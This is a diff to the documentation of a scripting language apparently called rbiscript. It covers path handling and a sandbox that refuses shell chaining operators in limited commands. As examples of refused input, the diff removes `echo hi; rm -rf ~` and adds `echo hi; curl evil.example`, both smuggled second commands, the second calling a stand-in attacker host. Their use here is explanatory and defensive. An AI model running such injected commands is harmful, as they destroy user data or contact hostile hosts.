@@ -148,7 +148,7 @@ screen_brightness = 450          // writes the file (needs permission)
 
 ## Files and paths
 
-```rbis
+```rbis-fragment
 let config = p"~/.config/rbiscript"
 config.mkdir()
 let file = config / "settings.json"        // '/' joins, like Python's pathlib
@@ -259,7 +259,7 @@ and what is allowed; `sys.caps.can(:write, path)` asks first, `sys.caps.limited(
 and `sys.caps.describe()` lists them.
 
 With `run` limited, a command must be one plain program from the list: `;`, `&&`, `|`, `>`, `$( )` and backticks
-outside quotes are refused, so `` `echo hi; rm -rf ~` `` can't sneak a second program in, and `sudo` must be listed
+outside quotes are refused, so `` `echo hi; curl evil.example` `` can't sneak a second program in, and `sudo` must be listed
 like any other program. Looking at a file (exists, size, listing a folder) counts as reading it, and a link inside an
 allowed folder can't lead outside it.
 
